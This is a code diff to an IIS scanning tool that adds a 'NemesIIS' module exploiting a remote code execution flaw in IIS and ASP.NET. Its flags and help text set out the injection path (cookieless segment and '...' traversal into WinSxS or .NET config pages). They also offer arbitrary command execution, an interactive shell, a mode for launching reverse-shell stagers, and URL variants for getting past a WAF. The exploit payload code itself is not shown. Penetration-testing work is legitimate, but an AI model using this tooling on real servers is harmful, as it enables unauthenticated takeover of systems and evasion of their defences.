@@ -65,6 +65,18 @@ type arguments struct {
 	LocationProbe     bool     `arg:"--location-probe" help:"compat alias of --bypass-probe (<location> control bypass is one of its classifications)" default:"false"`
 	DesyncProbe       bool     `arg:"--desync-probe" help:"raw-socket test for the HTTP request-smuggling preconditions: (http) does the back end forward a coexisting Content-Length + Transfer-Encoding and frame by TE (incl. obfuscated TE and bare-LF-hidden TE); (https) which RFC 9113-illegal HTTP/2 inputs http.sys accepts (h2->h1 downgrade preconditions, e.g. a space in :path). Read-only (smuggled request is GET /), with a pure-CL control so a non-vulnerable host is not misreported. Also runs automatically (quiet, once per host, silent unless a precondition is found) under --auto/--full" default:"false"`
 	DirConfirm        []string `arg:"--dir-confirm,separate" help:"wildcard-free confirmation that a full 8.3 short name is a real DIRECTORY alias (repeatable; comma-lists ok). A direct GET (no '*'/'?') of a real directory alias routes into the managed pipeline (ASP.NET 404, no substatus) while a nonexistent name yields the native IIS 404.0 (substatus + Physical Path). Confirmation-only, directory-only; useful where a WAF strips the wildcard. Calibrates against a fake name first" placeholder:"SHORTNAME"`
+	NemesIIS          bool     `arg:"--nemesiis" help:"NemesIIS (CVE-2026-142748): unauthenticated RCE in IIS + ASP.NET Framework (< 4.6.2, unpatched before 2026-12-08). Standalone: validates the flaw by making the target compile+run an injected VB payload that echoes a random marker + its machine name (benign check). Add --cmd to run a command instead. Uses a raw socket for the byte-exact exploit path (/(X(A))/ cookieless + '...' traversal into the WinSxS aspnet_webadmin page). Also runs automatically (quiet, once per IIS host, silent unless vulnerable) under --auto/--full. AUTHORISED TARGETS ONLY" default:"false"`
+	NemesCmd          string   `arg:"--cmd" help:"with --nemesiis: command to execute via the CVE-2026-142748 RCE (runs as the w3wp.exe app-pool identity). Output is read back through %TEMP%; pipes/redirection/quotes work (carried in a request header). Omit to only check" placeholder:"COMMAND"`
+	NemesTechnique    string   `arg:"--nemesiis-technique" help:"NemesIIS injection technique: auto (default, check only: sweep universal then csharp, stop on the first hit) | universal (WinSxS VB page, no existing page needed, webroot must be on C:) | page-cookieless (existing VB page + cookieless, bypasses maxUrlLength) | page (VulnCheck-style, needs an existing VB page) | csharp (C# injection into Microsoft.NET\\Framework[64]\\<ver>\\Config\\DefaultWsdlHelpGenerator.aspx; 6 built-in landing pages across .NET 1.1/2.0/4.0 x x86/x64, no WinSxS). auto applies only to --nemesiis check; with --cmd it resolves to universal (pick csharp/page* explicitly if you want a different exec)" placeholder:"NAME" default:"auto"`
+	NemesPage         string   `arg:"--nemesiis-page" help:"existing VB .aspx page for the NemesIIS page/page-cookieless techniques (e.g. /v.aspx)" placeholder:"PATH"`
+	NemesWinsxs       []string `arg:"--nemesiis-winsxs,separate" help:"pin a specific WinSxS aspnet_webadmin directory name for NemesIIS (repeatable; skips the built-in candidate list). Get it on a same-build host with: dir C:\\Windows\\WinSxS\\*aspnet_webadmin* /b" placeholder:"DIR"`
+	NemesBasePath     string   `arg:"--nemesiis-base-path" help:"NemesIIS application virtual directory (default /). Set for child apps (e.g. /owa/auth)" placeholder:"PATH" default:"/"`
+	NemesDots         int      `arg:"--nemesiis-dots" help:"number of '...' traversal segments for the NemesIIS universal technique; must be >= depth from webroot back to C:\\ (raise for deep webroots)" placeholder:"N" default:"8"`
+	NemesMaxSegment   int      `arg:"--nemesiis-max-segment" help:"http.sys UrlSegmentMaxLength for NemesIIS (default 260); raise only if the target changed that registry value" placeholder:"N" default:"260"`
+	NemesExec         string   `arg:"--nemesiis-exec" help:"NemesIIS --cmd execution mode: temp (default, two requests: runs the command and captures stdout+stderr via %TEMP% files) | shell (one request, WScript.Shell.Exec reflects stdout in the response body, no disk artifacts, stdout only) | psi (one request, both stdout AND stderr in the response body split by byte 0x01, no disk artifacts) | stage (fire-and-forget: WScript.Shell.Run with waitOnReturn=False, returns immediately; captures no output, for reverse-shell / PowerShell stagers whose callback goes to your listener)" placeholder:"MODE" default:"temp"`
+	NemesShell        bool     `arg:"--nemesiis-shell" help:"NemesIIS interactive REPL shell: reads commands from stdin, executes each via the configured --nemesiis-exec mode, prints the output. On the FIRST command, sweeps the full candidate list to find a working landing page; later commands reuse it, so each follow-up is 1-2 requests instead of ~60. Ctrl-D (EOF) to exit. Requires --nemesiis" default:"false"`
+	NemesURLStyle     string   `arg:"--nemesiis-url-style" help:"NemesIIS universal-technique URL shape, for WAF bypass: plain (default, 'Windows/WinSxS/') | case (mixed-case 'WiNdOwS/WiNsXs/') | backslash ('Windows\\WinSxS\\') | combo (both) | sweep (try every style per candidate; 4× requests). HTTP.sys normalises these server-side, so the exploit still lands; only the bytes a WAF regexes on change" placeholder:"MODE" default:"plain"`
+	NemesStopOnFirst  bool     `arg:"--nemesiis-stop-on-first" help:"NemesIIS: stop after the first candidate fails instead of trying the rest of the WinSxS list" default:"false"`
 	PathInfoProbe     []string `arg:"--pathinfo-probe,separate" help:"detect, black-box, whether a handler CONSUMES Request.PathInfo as a filesystem path (an arbitrary-file-read / CWE-22 CANDIDATE, an APPLICATION bug not an IIS bug). Give an extension-mapped handler URL (.aspx/.ashx/.asmx/.svc); it appends a benign PathInfo tail as a control, then a URL-legal but Windows-path-illegal char (|/\") — a 5xx differential means the handler maps PathInfo to a path (MapPath/File.*) — plus a reflection and physical-path-leak check. Flags a CANDIDATE only (verify by reading a known file); never exfiltrates. Also runs quietly under --auto/--full on resolved PathInfo-capable handler names, printing only a medium/high candidate (repeatable; comma-lists ok)" placeholder:"URL"`
 	SourceProbe       bool     `arg:"--source-probe" help:"PT SWARM/DuoDrop source-code disclosure probe (CVE-2023-36899): give a reconstructed file URL under a protected .NET folder (e.g. https://host/bin/App.dll — get the 8.3 name from --index first) and it attempts the cookieless double-token split-join download (/(S(X))/b/(S(X))in/App.dll) that re-forms the hiddenSegment. Fires only where aggressive cookieless removal is active (unpatched, or RestoreAggressiveCookielessPathRemoval=true) with runAllManagedModulesForAllRequests=true for static targets" default:"false"`
 	LootDir           string   `arg:"--loot-dir" help:"directory for saved source-disclosure loot (DLLs); files land in <dir>/<host>/<path>. Analyse them with 'shortloot'" placeholder:"DIR" default:"shortscan-loot"`
@@ -391,6 +403,7 @@ func Run() {
 		"desync-probe":   args.DesyncProbe,
 		"dir-confirm":    len(args.DirConfirm) > 0,
 		"pathinfo-probe": len(args.PathInfoProbe) > 0,
+		"nemesiis":       args.NemesIIS,
 	}
 	var active []string
 	for name, set := range standaloneModes {
@@ -401,6 +414,51 @@ func Run() {
 	if len(active) > 1 {
 		sort.Strings(active)
 		p.Fail(fmt.Sprintf("%s are standalone modes and cannot be combined", strings.Join(active, ", ")))
+	}
+	if args.NemesCmd != "" && !args.NemesIIS {
+		p.Fail("--cmd is the NemesIIS exploit command and requires --nemesiis")
+	}
+	if args.NemesShell && !args.NemesIIS {
+		p.Fail("--nemesiis-shell requires --nemesiis")
+	}
+	if args.NemesShell && args.NemesCmd != "" {
+		p.Fail("--nemesiis-shell and --cmd are mutually exclusive (shell takes commands from stdin)")
+	}
+	if args.NemesIIS {
+		switch args.NemesTechnique {
+		case "", "auto", "universal", "page", "page-cookieless", "csharp":
+		default:
+			p.Fail("nemesiis-technique must be one of: auto, universal, page, page-cookieless, csharp")
+		}
+		if args.NemesTechnique == "" {
+			args.NemesTechnique = "auto"
+		}
+		// "auto" is a check-only sentinel (sweep universal then csharp). For exec
+		// (--cmd), resolve it to "universal" here so the exec path doesn't need to
+		// re-implement the multi-technique sweep (which would also run into the
+		// csharp+temp incompatibility — csharp has no 2-request temp payload).
+		if args.NemesTechnique == "auto" && args.NemesCmd != "" {
+			args.NemesTechnique = "universal"
+		}
+		if (args.NemesTechnique == "page" || args.NemesTechnique == "page-cookieless") && args.NemesPage == "" {
+			p.Fail("--nemesiis-technique " + args.NemesTechnique + " also requires --nemesiis-page (e.g. /v.aspx)")
+		}
+		switch args.NemesExec {
+		case "", "temp", "shell", "psi", "stage":
+		default:
+			p.Fail("nemesiis-exec must be one of: temp, shell, psi, stage")
+		}
+		if args.NemesTechnique == "csharp" && (args.NemesExec == "temp" || args.NemesExec == "") {
+			// The temp mode's spawn/read payloads are VB; they don't compile as C#.
+			// The csharp technique currently only supports the single-request exec
+			// modes (which reuse the C# payload family via nemesBuildCSharpSegment).
+			p.Fail("nemesiis-technique csharp requires --nemesiis-exec shell|psi|stage (temp mode is VB-only)")
+		}
+		switch args.NemesURLStyle {
+		case "", "plain", "case", "backslash", "combo", "sweep":
+		default:
+			p.Fail("nemesiis-url-style must be one of: plain, case, backslash, combo, sweep")
+		}
 	}
 	if len(args.CrawlSeeds) > 0 || args.ReferenceOnly {
 		args.CrawlReferences = true
@@ -701,6 +759,14 @@ func Run() {
 	}
 	if len(args.PathInfoProbe) > 0 {
 		runPathInfoProbe(args.PathInfoProbe, hc, st)
+		printFinishedStats(st)
+		return
+	}
+	if args.NemesIIS {
+		if len(args.Urls) == 0 {
+			p.Fail("nemesiis requires at least one target URL (e.g. http://host/); add --cmd to exploit, omit it to only check")
+		}
+		runNemesIIS(args.Urls, st)
 		printFinishedStats(st)
 		return
 	}
